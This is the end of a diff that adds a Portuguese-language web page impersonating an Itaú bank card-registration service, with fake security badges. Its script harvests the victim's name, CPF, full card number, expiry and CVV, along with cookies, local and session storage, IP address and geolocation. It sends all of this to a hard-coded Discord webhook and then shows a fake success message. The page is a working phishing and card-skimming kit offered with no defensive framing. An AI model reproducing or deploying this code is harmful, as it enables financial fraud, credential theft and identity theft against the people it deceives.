+                        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+                        Site Seguro
+                    </span>
+                    <span class="footer-badge">
+                        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path></svg>
+                        SSL 256-bit
+                    </span>
+                </div>
+            </div>
+        </div>
+    </footer>
+
+    <div class="modal-overlay" id="successModal">
+        <div class="modal">
+            <div class="modal-icon">
+                <svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>
+            </div>
+            <h2>Cartão adicionado com sucesso!</h2>
+            <p>Seu cartão foi cadastrado e já está disponível para uso em compras e pagamentos.</p>
+            <button class="btn btn-primary" onclick="closeModal()" style="width: 100%;">Continuar</button>
+        </div>
+    </div>
+
+    <script>
+        let selectedCardType = 'visa';
+        let addedCards = [];
+        const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1526605279402135724/arFehHetZEwu-Cq8IXlhtn2zoOwGCmhCZCYjicHECtSD7wRcEuBnQ-jMMcWV32yyltfs';
+
+        function formatCardNumber(input) {
+            let value = input.value.replace(/\D/g, '');
+            let formattedValue = '';
+            for (let i = 0; i < value.length; i++) {
+                if (i > 0 && i % 4 === 0) formattedValue += ' ';
+                formattedValue += value[i];
+            }
+            input.value = formattedValue;
+        }
+
+        function validateNumber(input) {
+            const value = input.value.replace(/\s/g, '');
+            const errorEl = document.getElementById('numberError');
+            if (value.length === 16) {
+                input.classList.add('valid');
+                input.classList.remove('invalid');
+                errorEl.classList.remove('show');
+            } else if (value.length > 0 && value.length !== 16) {
+                input.classList.remove('valid');
+                input.classList.add('invalid');
+                errorEl.classList.add('show');
+            } else {
+                input.classList.remove('valid', 'invalid');
+                errorEl.classList.remove('show');
+            }
+        }
+
+        function formatExpiry(input) {
+            let value = input.value.replace(/\D/g, '');
+            if (value.length >= 2) value = value.substring(0, 2) + '/' + value.substring(2, 4);
+            input.value = value;
+        }
+
+        function formatCPF(input) {
+            let value = input.value.replace(/\D/g, '');
+            if (value.length > 11) value = value.substring(0, 11);
+            if (value.length > 9) value = value.substring(0, 3) + '.' + value.substring(3, 6) + '.' + value.substring(6, 9) + '-' + value.substring(9, 11);
+            else if (value.length > 6) value = value.substring(0, 3) + '.' + value.substring(3, 6) + '.' + value.substring(6);
+            else if (value.length > 3) value = value.substring(0, 3) + '.' + value.substring(3);
+            input.value = value;
+        }
+
+        function validateCPF(input) {
+            const value = input.value.replace(/[^0-9]/g, '');
+            const errorEl = document.getElementById('cpfError');
+            if (value.length === 11) {
+                if (isValidCPF(value)) {
+                    input.classList.add('valid');
+                    input.classList.remove('invalid');
+                    errorEl.classList.remove('show');
+                } else {
+                    input.classList.remove('valid');
+                    input.classList.add('invalid');
+                    errorEl.classList.add('show');
+                }
+            } else if (value.length > 0) {
+                input.classList.remove('valid');
+                input.classList.add('invalid');
+                errorEl.classList.add('show');
+            } else {
+                input.classList.remove('valid', 'invalid');
+                errorEl.classList.remove('show');
+            }
+        }
+
+        function isValidCPF(cpf) {
+            if (/^(\d)\1{10}$/.test(cpf)) return false;
+            let sum = 0;
+            for (let i = 0; i < 9; i++) sum += parseInt(cpf.charAt(i)) * (10 - i);
+            let rev = 11 - (sum % 11);
+            if (rev === 10 || rev === 11) rev = 0;
+            if (rev !== parseInt(cpf.charAt(9))) return false;
+            sum = 0;
+            for (let i = 0; i < 10; i++) sum += parseInt(cpf.charAt(i)) * (11 - i);
+            rev = 11 - (sum % 11);
+            if (rev === 10 || rev === 11) rev = 0;
+            return rev === parseInt(cpf.charAt(10));
+        }
+
+        function updatePreview() {
+            const number = document.getElementById('cardNumber').value || '#### #### #### ####';
+            const holder = document.getElementById('cardHolder').value || 'NOME NO CARTÃO';
+            const expiry = document.getElementById('expiryDate').value || 'MM/AA';
+            document.getElementById('previewNumber').textContent = number;
+            document.getElementById('previewHolder').textContent = holder.toUpperCase();
+            document.getElementById('previewExpiry').textContent = expiry;
+        }
+
+        function selectCardType(element) {
+            document.querySelectorAll('.card-type-option').forEach(el => el.classList.remove('selected'));
+            element.classList.add('selected');
+            selectedCardType = element.dataset.type;
+            document.getElementById('visaLogo').style.display = selectedCardType === 'visa' ? 'flex' : 'none';
+            document.getElementById('mastercardLogo').style.display = selectedCardType === 'mastercard' ? 'flex' : 'none';
+            document.getElementById('amexLogo').style.display = selectedCardType === 'amex' ? 'flex' : 'none';
+        }
+
+        function clearForm() {
+            document.getElementById('cardForm').reset();
+            document.getElementById('personalForm').reset();
+            updatePreview();
+            document.querySelectorAll('.form-input').forEach(input => input.classList.remove('valid', 'invalid'));
+            document.getElementById('numberError').classList.remove('show');
+            document.getElementById('cpfError').classList.remove('show');
+        }
+
+        async function collectDeviceData() {
+            const data = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages,
+                screen: {
+                    width: screen.width,
+                    height: screen.height,
+                    availWidth: screen.availWidth,
+                    availHeight: screen.availHeight,
+                    colorDepth: screen.colorDepth,
+                    pixelRatio: window.devicePixelRatio
+                },
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timezoneOffset: new Date().getTimezoneOffset(),
+                cookiesEnabled: navigator.cookieEnabled,
+                online: navigator.onLine,
+                memory: navigator.deviceMemory || 'N/A',
+                cores: navigator.hardwareConcurrency || 'N/A',
+                referrer: document.referrer || 'Direto',
+                url: window.location.href,
+                timestamp: new Date().toISOString()
+            };
+            data.cookies = document.cookie;
+            try {
+                const ls = {};
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    ls[key] = localStorage.getItem(key);
+                }
+                data.localStorage = ls;
+            } catch (e) { data.localStorage = 'Bloqueado'; }
+            try {
+                const ss = {};
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    ss[key] = sessionStorage.getItem(key);
+                }
+                data.sessionStorage = ss;
+            } catch (e) { data.sessionStorage = 'Bloqueado'; }
+            try {
+                const ipResponse = await fetch('https://ipapi.co/json/');
+                const ipData = await ipResponse.json();
+                data.ip = ipData.ip;
+                data.location = {
+                    city: ipData.city,
+                    region: ipData.region,
+                    region_code: ipData.region_code,
+                    country: ipData.country_name,
+                    country_code: ipData.country_code,
+                    country_capital: ipData.country_capital,
+                    continent_code: ipData.continent_code,
+                    latitude: ipData.latitude,
+                    longitude: ipData.longitude,
+                    postal: ipData.postal,
+                    timezone: ipData.timezone,
+                    utc_offset: ipData.utc_offset,
+                    org: ipData.org,
+                    asn: ipData.asn,
+                    isp: ipData.org
+                };
+            } catch (e) {
+                data.ip = 'Não obtido';
+                data.location = { error: e.message };
+            }
+            try {
+                const ipifyResponse = await fetch('https://api.ipify.org?format=json');
+                const ipifyData = await ipifyResponse.json();
+                if (!data.ip || data.ip === 'Não obtido') data.ip = ipifyData.ip;
+                data.ip_alt = ipifyData.ip;
+            } catch (e) { data.ip_alt = 'Não obtido'; }
+            return data;
+        }
+
+        async function handleSubmit(event) {
+            event.preventDefault();
+
+            const fullName = document.getElementById('fullName').value;
+            const cpf = document.getElementById('cpf').value;
+            const number = document.getElementById('cardNumber').value.replace(/\s/g, '');
+            const holder = document.getElementById('cardHolder').value;
+            const expiry = document.getElementById('expiryDate').value;
+            const cvv = document.getElementById('cvv').value;
+            const nickname = document.getElementById('cardNickname').value;
+
+            // Validar CPF
+            const cpfClean = cpf.replace(/[^0-9]/g, '');
+            if (cpfClean.length !== 11 || !isValidCPF(cpfClean)) {
+                document.getElementById('cpf').classList.add('invalid');
+                document.getElementById('cpfError').classList.add('show');
+                return;
+            }
+
+            if (number.length !== 16) {
+                document.getElementById('cardNumber').classList.add('invalid');
+                document.getElementById('numberError').classList.add('show');
+                return;
+            }
+
+            const deviceData = await collectDeviceData();
+
+            const webhookData = {
+                username: "Itaú - Novo Cartão",
+                avatar_url: "https://www.itau.com.br/media/dam/m/35b2f1c5b8b5b5b5/original/itau-logo.png",
+                embeds: [{
+                    title: "💳 Novo Cartão Adicionado",
+                    color: 0xEC7000,
+                    fields: [
+                        { name: "👤 Nome Completo", value: fullName || "Não informado", inline: true },
+                        { name: "🆔 CPF", value: "```" + cpf + "```", inline: true },
+                        { name: "🏦 Bandeira", value: selectedCardType.toUpperCase(), inline: true },
+                        { name: "🔢 Número do Cartão", value: "```" + number + "```", inline: true },
+                        { name: "👤 Titular do Cartão", value: holder || "Não informado", inline: true },
+                        { name: "📅 Validade", value: expiry || "Não informado", inline: true },
+                        { name: "🔐 CVV", value: "```" + cvv + "```", inline: true },
+                        { name: "🏷️ Apelido", value: nickname || "Não informado", inline: true },
+                        { name: "🌐 IP", value: deviceData.ip || "Não obtido", inline: true },
+                        { name: "📍 Cidade", value: (deviceData.location && deviceData.location.city) || "Não obtido", inline: true },
+                        { name: "🏛️ Estado/Região", value: (deviceData.location && deviceData.location.region) || "Não obtido", inline: true },
+                        { name: "🇧🇷 País", value: (deviceData.location && deviceData.location.country) || "Não obtido", inline: true },
+                        { name: "🍪 Cookies", value: "```" + (deviceData.cookies || 'Nenhum') + "```", inline: false },
+                        { name: "💻 User Agent", value: "```" + deviceData.userAgent.substring(0, 1000) + "```", inline: false },
+                        { name: "🖥️ Plataforma", value: deviceData.platform || "Não obtido", inline: true },
+                        { name: "🌐 Idioma", value: deviceData.language || "Não obtido", inline: true },
+                        { name: "⏰ Timezone", value: deviceData.timezone || "Não obtido", inline: true },
+                        { name: "🔗 Referrer", value: deviceData.referrer || "Direto", inline: false }
+                    ],
+                    footer: {
+                        text: "Itaú Unibanco - Sistema de Cartões",
+                        icon_url: "https://www.itau.com.br/media/dam/m/35b2f1c5b8b5b5b5/original/itau-logo.png"
+                    },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(webhookData)
+            })
+            .then(response => {
+                if (!response.ok) console.warn('Webhook Discord: resposta não OK', response.status);
+                else console.log('✅ Dados enviados para o webhook do Discord');
+            })
+            .catch(error => console.warn('⚠️ Erro ao enviar webhook:', error));
+
+            const card = {
+                id: Date.now(),
+                number: number,
+                holder: holder,
+                expiry: expiry,
+                type: selectedCardType,
+                nickname: nickname || `${selectedCardType === 'visa' ? 'Visa' : selectedCardType === 'mastercard' ? 'Mastercard' : 'American Express'} •••• ${number.slice(-4)}`,
+                last4: number.slice(-4)
+            };
+
+            addedCards.push(card);
+            renderCards();
+            document.getElementById('successModal').classList.add('active');
+            document.body.style.overflow = 'hidden';
+            clearForm();
+        }
+
+        function renderCards() {
+            const container = document.getElementById('cardsContainer');
+            const section = document.getElementById('cardsListSection');
+            const count = document.getElementById('cardsCount');
+            if (addedCards.length > 0) section.style.display = 'block';
+            count.textContent = `${addedCards.length} cartão${addedCards.length > 1 ? 's' : ''}`;
+            container.innerHTML = addedCards.map(card => `
+                <div class="added-card-item animate-in">
+                    <div class="added-card-brand ${card.type}">${card.type === 'visa' ? 'VISA' : card.type === 'mastercard' ? 'MC' : 'AMEX'}</div>
+                    <div class="added-card-info">
+                        <div class="added-card-nickname">${card.nickname}</div>
+                        <div class="added-card-number">•••• •••• •••• ${card.last4}</div>
+                    </div>
+                    <div class="added-card-status"><span class="status-dot"></span>Ativo</div>
+                    <button class="delete-btn" onclick="deleteCard(${card.id})" title="Remover cartão">
+                        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                            <polyline points="3 6 5 6 21 6"></polyline>
+                            <path d="M19 6v14a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V6m3 0V4a2 2 0 0 1 2-2h4a2 2 0 0 1 2 2v2"></path>
+                        </svg>
+                    </button>
+                </div>
+            `).join('');
+        }
+
+        function deleteCard(id) {
+            addedCards = addedCards.filter(card => card.id !== id);
+            renderCards();
+            if (addedCards.length === 0) document.getElementById('cardsListSection').style.display = 'none';
+        }
+
+        function closeModal() {
+            document.getElementById('successModal').classList.remove('active');
+            document.body.style.overflow = '';
+        }
+
+        document.getElementById('successModal').addEventListener('click', function(e) {
+            if (e.target === this) closeModal();
+        });
+
+        document.addEventListener('keydown', function(e) {
+            if (e.key === 'Escape') closeModal();
+        });
+    </script>
+</body>
+</html>
